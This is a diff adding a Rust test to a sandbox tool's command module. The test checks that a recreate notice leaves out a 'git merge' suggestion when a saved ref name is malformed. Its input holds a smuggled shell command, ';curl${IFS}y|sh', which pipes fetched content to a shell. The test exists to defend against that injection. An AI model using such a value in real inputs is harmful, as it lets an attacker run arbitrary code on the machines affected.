@@ -1296,6 +1296,13 @@ fn stop_for_recreate_returns_moved_work_notes_for_the_notice() {
         format!("Recreating claude-1: {note}. The newest work is in refs/nanosb/rcr00001-moved-1: the new sandbox opens without it, from its own branch (`git merge refs/nanosb/rcr00001-moved-1` there brings it in).")
     );
     assert!(crate::commands::env::recreate_saved_notice("claude-1", &[]).is_none());
+    // A ref in a command is always a plain name.
+    let odd = [
+        "app: the clone was on side, not b; its work was saved as refs/nanosb/x;curl${IFS}y|sh"
+            .to_string(),
+    ];
+    let said = crate::commands::env::recreate_saved_notice("claude-1", &odd).unwrap();
+    assert!(!said.contains("git merge"), "{said}");
 }
 
 // ── Picks (store entries a sandbox uses) ──────────────────────────────────
